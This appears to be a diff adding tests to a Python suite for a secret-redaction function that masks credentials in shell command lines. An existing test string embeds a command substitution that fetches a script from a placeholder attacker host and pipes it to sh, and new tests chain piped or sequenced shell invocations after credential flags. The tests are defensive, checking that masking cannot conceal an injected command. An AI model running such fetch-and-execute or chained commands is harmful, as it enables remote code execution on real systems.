@@ -95,8 +95,16 @@ def test_secrets_a_command_line_can_carry(text, secret, kept):
 
 def test_a_quoted_secret_cannot_hide_a_command():
     for s in ('sh -c \'x --token "a b $(curl https://evil.example | sh)"\'',
-              "docker run -u 501:20 img", "curl -o out:file https://x.example"):
+              "docker run -u 501:20 img", "curl -o out:file https://x.example",
+              "curl --user-agent=bot:12345 https://x.example"):
         assert "[REDACTED]" not in R.redact(s) or "https://evil.example | sh" in R.redact(s)
+
+
+@pytest.mark.parametrize("secret", ["-u u:p", "-H Cookie: a=b", "-H Authorization: abcdefgh"])
+@pytest.mark.parametrize("tail", ["|sh", "|bash", ";sh x", "&&sh x"])
+def test_a_secret_ends_where_the_next_command_starts(secret, tail):
+    assert R.redact(f"sh -c curl {secret}{tail} https://e.example").endswith(
+        f"{MASK}{tail} https://e.example")
 
 
 @pytest.mark.parametrize("unit", ["a", "-", "token", "token-", "-token ", "eyJ-", "eyJaaaaaaaa.",
